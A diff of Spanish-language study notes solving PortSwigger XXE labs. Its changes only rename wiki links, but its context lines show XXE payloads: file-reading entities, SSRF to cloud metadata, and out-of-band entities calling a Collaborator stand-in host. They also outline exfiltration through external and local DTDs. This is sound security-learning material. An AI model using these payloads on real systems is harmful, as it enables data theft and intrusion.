@@ -25,7 +25,7 @@ Entidad externa → lectura de `/etc/passwd` → SSRF → ciego (OOB directo, lu
 ### Exploiting XXE using external entities to retrieve files
 
 > [!example]- Solución
-> **Aísla:** lectura de archivo → [[XXE - lectura de archivos]]
+> **Aísla:** lectura de archivo → [[XXE - canal directo]]
 >
 > 1. "Check stock" manda un XML: `<?xml ...?><stockCheck><productId>1</productId><storeId>1</storeId></stockCheck>`. El parser procesa entidades.
 > 2. Declaro una entidad externa que lea un archivo y la referencio donde el valor **se refleja** en la respuesta (el `productId`).
@@ -41,7 +41,7 @@ Entidad externa → lectura de `/etc/passwd` → SSRF → ciego (OOB directo, lu
 ### Exploiting XXE to perform SSRF attacks
 
 > [!example]- Solución
-> **Aísla:** XXE → SSRF → [[XXE - a SSRF]]
+> **Aísla:** XXE → SSRF → [[MOC - XXE]]
 >
 > 1. Mismo XML reflejado, pero ahora la entidad apunta a una **URL interna** en vez de a un archivo: el parser hace la petición por mí.
 > 2. Objetivo del lab: la metadata de la nube (`http://169.254.169.254/`).
@@ -53,7 +53,7 @@ Entidad externa → lectura de `/etc/passwd` → SSRF → ciego (OOB directo, lu
 ### Blind XXE with out-of-band interaction
 
 > [!example]- Solución
-> **Aísla:** XXE ciego → [[XXE - ciego]]
+> **Aísla:** XXE ciego → [[XXE - canal fuera de banda]]
 >
 > 1. El valor **no** se refleja. Uso Collaborator: si el parser resuelve mi entidad externa, hay XXE.
 > 2. **Payload:** `<!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://BURP-COLLAB">]>` y `&xxe;` en `productId`.
@@ -64,7 +64,7 @@ Entidad externa → lectura de `/etc/passwd` → SSRF → ciego (OOB directo, lu
 ### Blind XXE with out-of-band interaction via XML parameter entities
 
 > [!example]- Solución
-> **Aísla:** [[XXE - ciego]]
+> **Aísla:** [[XXE - canal fuera de banda]]
 >
 > 1. Igual que el anterior pero filtran las entidades **generales** (`&xxe;`). Uso **entidad parámetro** (`%`), que vive en el DTD y suele escapar al filtro.
 > 2. **Payload:** `<!DOCTYPE foo [<!ENTITY % xxe SYSTEM "http://BURP-COLLAB"> %xxe; ]>`.
@@ -75,7 +75,7 @@ Entidad externa → lectura de `/etc/passwd` → SSRF → ciego (OOB directo, lu
 ### Exploiting blind XXE to exfiltrate data using a malicious external DTD
 
 > [!example]- Solución
-> **Aísla:** exfil ciego → [[XXE - exfiltración ciega]]
+> **Aísla:** exfil ciego → [[XXE - canal fuera de banda]]
 >
 > 1. XXE ciego y filtran lo directo: hay que exfiltrar el contenido de un archivo sin reflejo. Monto una **DTD externa** en el exploit server que lee el archivo y lo manda en una URL a Collaborator.
 > 2. Subo a `EXPLOIT-SERVER/malicious.dtd`:
@@ -94,7 +94,7 @@ Entidad externa → lectura de `/etc/passwd` → SSRF → ciego (OOB directo, lu
 ### Exploiting blind XXE to retrieve data via error messages
 
 > [!example]- Solución
-> **Aísla:** [[XXE - exfiltración ciega]]
+> **Aísla:** [[XXE - canal fuera de banda]]
 >
 > 1. Sin Collaborator: exfiltro por **mensaje de error**. Provoco un error de parseo cuya ruta inexistente contiene el contenido del archivo.
 > 2. DTD externa en el exploit server:
@@ -141,7 +141,7 @@ Entidad externa → lectura de `/etc/passwd` → SSRF → ciego (OOB directo, lu
 ### Exploiting XXE to retrieve data by repurposing a local DTD
 
 > [!warning] Pasos de memoria — verificar contra el lab (expert)
-> **Aísla:** reutilización de DTD local → [[XXE - exfiltración ciega]]
+> **Aísla:** reutilización de DTD local → [[XXE - canal fuera de banda]]
 >
 > 1. No hay DTD externa alcanzable (sin salida de red). Truco: **reusar una DTD que ya existe** en el sistema y redefinir una de sus entidades parámetro internas para encadenar la exfil por error.
 > 2. Localizar una DTD presente: GNOME trae `/usr/share/yelp/dtd/docbookx.dtd`, que define entidades parámetro internas (p. ej. `ISOamso`).
@@ -163,7 +163,7 @@ Entidad externa → lectura de `/etc/passwd` → SSRF → ciego (OOB directo, lu
 
 ## Qué me llevo
 
-- [ ] Validar → [[XXE - lectura de archivos]] · [[XXE - ciego]] · [[XXE - exfiltración ciega]] · [[XXE - a SSRF]] (`probado:` → fecha, `contexto: portswigger-academy`)
+- [ ] Validar → [[XXE - canal directo]] · [[XXE - canal fuera de banda]] · [[MOC - XXE]] (`probado:` → fecha, `contexto: portswigger-academy`)
 - [ ] DTD de exfil y por error → [[XXE formatos - matriz de referencia]]
 
 ## Notas
